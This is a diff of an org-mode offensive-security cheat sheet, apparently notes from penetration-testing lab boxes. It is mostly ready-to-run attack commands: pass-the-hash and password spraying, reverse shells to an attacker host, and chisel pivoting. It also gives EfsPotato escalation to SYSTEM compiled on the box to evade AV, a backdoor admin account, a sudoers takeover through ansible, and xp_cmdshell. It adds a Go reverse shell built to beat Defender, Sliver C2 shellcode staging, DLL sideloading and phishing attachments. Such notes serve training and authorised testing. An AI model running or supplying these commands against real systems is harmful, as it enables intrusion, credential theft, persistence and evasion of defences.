-evil-winrm -i $ip -u USER -p 'PASS'
-evil-winrm -i $ip -u USER -H '<nt_hash>'          # pass-the-hash
-
-# spray a cracked password / hash everywhere, every protocol
-nxc smb   $ip -u users.txt -p 'PASS' --continue-on-success
-nxc winrm $ip -u USER -H '<hash>'
-#+end_src
-#+begin_note
-*(Pwn3d!)* in nxc = admin on that host. WinRM(5985) and RDP(3389) are governed
-by DIFFERENT groups (Remote Management Users vs Remote Desktop Users) — a WinRM
-failure says nothing about RDP. Always try both. When a spray tool flags every
-pair valid, its failure string moved under rate-limiting — verify by hand.
-#+end_note
-
-RunasCs (spawn a shell as another *local* user you have creds for):
-#+begin_src powershell
-upload RunasCs.exe
-./RunasCs.exe LOCALUSER 'PASS' cmd.exe -r $lhost:4444
-#+end_src
-
-* 14. Pivoting & tunneling
-** chisel — reverse SOCKS (reach a network only the pivot sees)
-#+begin_src sh
-# attacker (server); --reverse is mandatory
-./chisel server -p 80 --reverse
-#+end_src
-#+begin_src powershell
-# pivot (client) — C:\Windows\Temp is writable
-./chisel.exe client $lhost:80 R:socks          # SOCKS5 on attacker 127.0.0.1:1080
-#+end_src
-#+begin_src conf
-# /etc/proxychains4.conf
-proxy_dns
-[ProxyList]
-socks5  127.0.0.1 1080
-#+end_src
-
-** chisel — single port forward (reach one internal service, e.g. a web app)
-#+begin_src powershell
-./chisel.exe client $lhost:8080 R:14123:127.0.0.1:14123
-# then browse http://127.0.0.1:14123 on the attacker
-#+end_src
-
-#+begin_note
-*Tune tools for a tunnel.* SOCKS can't carry 10 parallel threads: drop threads,
-raise timeout, and prefer a tool's native proxy over proxychains.
-#+end_note
-#+begin_src sh
-proxychains -q curl -I http://$ip
-gobuster dir --proxy socks5://127.0.0.1:1080 -u http://$ip \
-  -w /usr/share/wordlists/dirb/common.txt -x html -t 5 --timeout 30s -b 301,404
-#+end_src
-
-* 15. Windows privilege escalation
-#+begin_src powershell
-whoami /priv
-whoami /all
-#+end_src
-
-** SeImpersonate → SYSTEM (Potato family)
-#+begin_note
-=SeImpersonatePrivilege= (IIS app pool, MSSQL service, many service accounts) →
-coerce a SYSTEM service onto a named pipe, steal its token, run as SYSTEM.
-Precompiled potato .exe gets flagged — compile EfsPotato.cs on the box with the
-in-box =csc.exe=.
-#+end_note
-#+begin_src powershell
-# .NET compiler is already present
-C:\Windows\Microsoft.Net\Framework\v4.0.30319\csc.exe /platform:x86 EfsPotato.cs -nowarn:1691,618
-.\EfsPotato.exe "cmd.exe /c C:\path\reverse.exe"
-.\EfsPotato.exe whoami                     # nt authority\system
-#+end_src
-
-** Persist / enable network admin
-#+begin_src powershell
-.\EfsPotato.exe "cmd.exe /c net user pentest Password123! /add && net localgroup administrators pentest /add"
-# local admins get a filtered token over the network — flip this to use WinRM/remote SAM
-.\EfsPotato.exe 'cmd.exe /c reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f'
-#+end_src
-
-** Loot after every Windows foothold
-- config files: =putty.conf=, =*.ini=, =*.config=, scripts, =web.config=
-- saved browser creds (DPAPI on disk AND cleartext in =msedge.exe= memory)
-- =netstat -ano= for internal-only services; =Get-Process= for live sessions
-- =C:\Users\= for other local accounts; =whoami /all= for local groups
-
-* 16. Linux privilege escalation
-#+begin_src sh
-sudo -l                             # NOPASSWD binaries → GTFOBins
-getcap -r / 2>/dev/null             # cap_dac_read_search on gawk = read any file
-find / -perm -4000 -type f 2>/dev/null   # SUID
-cat ~/.bash_history                 # leaked DB/system creds, reused elsewhere
-id                                  # check euid after any SUID attempt (not whoami)
-#+end_src
-
-Common wins seen in these boxes:
-- readable/mis-permissioned SSH key → =chmod 600 id_rsa; ssh -i id_rsa user@$ip=
-- =sudo ansible-playbook= (or find/vim/awk) → arbitrary root via a controlled
-  playbook (quote the heredoc =<<'EOF'= so =(ALL)= isn't mangled):
-#+begin_src sh
-cat > p.yml <<'EOF'
-- hosts: localhost
-  tasks:
-    - shell: echo 'user ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers
-EOF
-sudo ansible-playbook p.yml ; sudo su -
-#+end_src
-- =cap_dac_read_search= on gawk → read root-only files:
-  =/usr/bin/gawk '//' /home/user/.ssh/id_rsa=
-- membership in =adm= → read restricted logs (secrets logged at DEBUG)
-- NFS: =showmount -e $ip= → a writable/exported share is a drop point
-
-* 17. MSSQL
+** Objective: MSSQL in the domain
 #+begin_src sh
 # Windows account → NTLM auth; SQL login → plain
 proxychains -q impacket-mssqlclient USER:'PASS'@$ip -windows-auth
@@ -524,7 +646,7 @@ EXEC master..xp_cmdshell 'whoami';
 EXEC xp_dirtree '\\$lhost\share';
 #+end_src
 
-* 18. Payloads, transfers & AV evasion
+* Appendix A — Payloads, delivery & AV evasion
 ** Custom Go reverse shell (beats signatured payloads under Defender)
 #+begin_src go
 package main
@@ -545,6 +667,31 @@ nc -lvnp 443
 penelope -p 443                       # auto-upgrades PTY, multi-session
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$lhost LPORT=443 -f exe > s.exe
 #+end_src
+
+** Sliver C2 (when a hand-rolled payload is caught by Defender)
+#+begin_note
+Sliver is an open-source C2 / adversary-emulation framework with built-in
+evasion. Reach for it when a simple reverse shell is flagged. Pre-compiled
+release artifacts exist per OS/arch (e.g. =sliver-server_darwin-arm64=,
+=sliver-client_linux-arm64= on Apple Silicon).
+#+end_note
+Stage it through whatever execution primitive you already have (here, the DLL
+sideload of Phase 3). The chain keeps the on-disk footprint tiny and generic:
+1. the sideloaded DLL runs a small *stager*;
+2. the stager pulls the Sliver shellcode (=shellc.bin=) from your HTTP server;
+3. the stager runs the shellcode in memory;
+4. a Sliver session calls back (e.g. =mtls= transport).
+#+begin_src text
+[server] sliver > sessions                       # list implants
+[server] sliver > use <session-id>
+[server] sliver (NAME) > migrate -p <pid>         # reparent into another process
+#+end_src
+#+begin_note
+*=migrate= moves the process, NOT the privilege.* It inherits the target
+process's token; migrating into another process of the same user gains you
+nothing privilege-wise. Escalate separately (Phase 5) — e.g. a looted autologon
+password + RDP.
+#+end_note
 
 ** Encode a PowerShell one-liner for a web shell (UTF-16LE base64)
 #+begin_src sh
@@ -571,7 +718,13 @@ swaks --to victim@host --from me@host --server host --port 25 \
   --attach-type application/octet-stream --attach @reverse.exe
 #+end_src
 
-* 19. Cracking reference
+** Cross-compile a Windows DLL (sideloading) on macOS/Linux
+#+begin_src sh
+x86_64-w64-mingw32-gcc -shared -o VERSION.dll version_proxy.c
+# proxy/forward to the real DLL in DllMain so the host app keeps working
+#+end_src
+
+* Appendix B — Cracking reference
 #+begin_src sh
 hashcat -m 13100 kerb.txt  rockyou.txt      # TGS-REP (kerberoast)
 hashcat -m 18200 asrep.txt rockyou.txt      # AS-REP
@@ -583,7 +736,6 @@ hashcat -m 31300 timeroast.txt rockyou.txt  # MS-SNTP (timeroast — computer ac
 keepass2john Database.kdb > h ; john h --wordlist=rockyou.txt
 pdf2john "doc.pdf"         > h ; john h --wordlist=rockyou.txt
 #+end_src
-
 #+begin_note
 *Rules beat a bigger wordlist.* When rockyou alone fails on a TGS/AS-REP/NTLM
 blob, add =-r /usr/share/hashcat/rules/best64.rule= before reaching for a larger
@@ -591,8 +743,10 @@ list — most lab passwords are a dictionary word + trivial mangle, which lives 
 =wordlist × best64=.
 #+end_note
 
-* 20. Pitfalls I keep hitting (read before you rage)
+* Appendix C — Pitfalls I keep hitting (read before you rage)
 - *Clock skew* (=KRB_AP_ERR_SKEW=) → =ntpdate $dc= before any Kerberos.
+- *Valid creds ≠ logon rights* → an =nxc rdp= =[+]= can still be refused by
+  Remote Desktop Users; a valid login may only be a writable-share handle.
 - *No LDAPS (636)* → add =-ldap-scheme ldap= to certipy.
 - *PKINIT unsupported/expired* → certipy =-ldap-shell= (Schannel).
 - *Forged cert → "client not trusted"* → PKINIT revocation check, not the SID:
@@ -604,6 +758,10 @@ list — most lab passwords are a dictionary word + trivial mangle, which lives 
 - *BloodHound is partial & dated* → misses local groups + deleted objects;
   re-collect after you change the domain; use =bloodyAD get writable=.
 - *WinRM != RDP* → different groups; try both channels.
+- *DLL sideload crashes the app* → your DLL must satisfy the expected exports;
+  proxy/forward to the real =System32= DLL, or the trigger (simulated user)
+  stops firing.
+- *=migrate= is not a privesc* → it only changes the host process/token.
 - *A tool reporting all-success* → its failure signal moved (rate-limit /
   changed response); don't key hydra/ffuf on a string that isn't there — use
   =-ac= / match on size.
@@ -613,7 +771,7 @@ list — most lab passwords are a dictionary word + trivial mangle, which lives 
 - *Backup Operators* — you don't need =SeBackupPrivilege= enabled in the token;
   =reg.py= does it server-side.
 
-* 21. Tool index — which tool, and when to reach for it
+* Appendix D — Tool index — which tool, and when to reach for it
 Every tool used across these boxes, grouped by the moment you need it.
 
 ** Recon & enumeration
@@ -623,6 +781,7 @@ Every tool used across these boxes, grouped by the moment you need it.
 | =rustscan=               | a faster initial sweep; feeds nmap                                          |
 | =nxc= (NetExec)          | the swiss army knife: validate creds, list shares/users, spray — over       |
 |                          | smb/ldap/winrm/mssql/rdp/ssh. =(Pwn3d!)= = admin on that host               |
+| =enum4linux-ng=          | RID cycling + broad SMB/RPC enum when you only have guest/null              |
 | =smbclient= / =.py=      | browse and pull files from a share once nxc shows it readable               |
 | =feroxbuster=/=gobuster= | directory brute on a web server (gobuster's native proxy for tunnels)       |
 | =ffuf=                   | vhost/subdomain fuzzing, and any POST fuzz (login spray, username oracle)   |
@@ -654,6 +813,7 @@ Every tool used across these boxes, grouped by the moment you need it.
 | =reg.py=               | exfil SAM/SYSTEM hives as Backup Operators (no SeBackup needed in the token)  |
 | =smbserver.py=         | attacker SMB share: receive hives, exfil NTDS, catch coerced auth             |
 | =mimikatz=             | read LSASS for logged-on creds once SYSTEM (mind AMSI/Defender)               |
+| =reg query Winlogon=   | read autologon DefaultUserName/DefaultPassword (cleartext) on workstations    |
 | =hashcat= / =john=     | crack offline: TGS/AS-REP/NTLM/NetNTLMv2, KeePass, PDF                        |
 | =keepass2john=/=pdf2john= | turn a .kdbx / .pdf into a crackable hash                                  |
 | =responder=            | capture NetNTLMv2 from coerced auth (=-I tun0=)                               |
@@ -664,6 +824,7 @@ Every tool used across these boxes, grouped by the moment you need it.
 | Tool               | Reach for it when...                                                              |
 |--------------------+-----------------------------------------------------------------------------------|
 | =evil-winrm=       | shell over WinRM; =-H <hash>= for pass-the-hash                                    |
+| =xfreerdp=         | interactive RDP once you have valid creds + logon rights                          |
 | =RunasCs=          | run a process/shell as another *local* account whose creds (pw or hash) you hold  |
 |                    | — the runas you can script. Classic use: you have a shell as user A but find a     |
 |                    | local service account B in =C:\Users=; =RunasCs.exe B 'PASS' cmd.exe -r LHOST:PORT= |
@@ -679,6 +840,8 @@ Every tool used across these boxes, grouped by the moment you need it.
 |-------------------+------------------------------------------------------------------------------------|
 | =msfvenom=        | generate a payload — incl. meterpreter when you need its features (screenshot, …)  |
 | =nc= / =penelope= | catch reverse shells (penelope auto-upgrades the PTY and handles multiple sessions)|
+| =Sliver=          | full C2 with evasion when a hand-rolled payload is flagged; stage the shellcode    |
 | =swaks=           | deliver a phishing mail / attachment through a mail server                         |
 | =EfsPotato=       | =SeImpersonate= → SYSTEM; compile the .cs on-box with =csc.exe= to dodge AV         |
 | Go (=go build=)   | a custom reverse shell that beats signatured payloads under Defender               |
+| MinGW (=*-gcc=)   | cross-compile a Windows DLL for search-order hijack / sideloading                  |
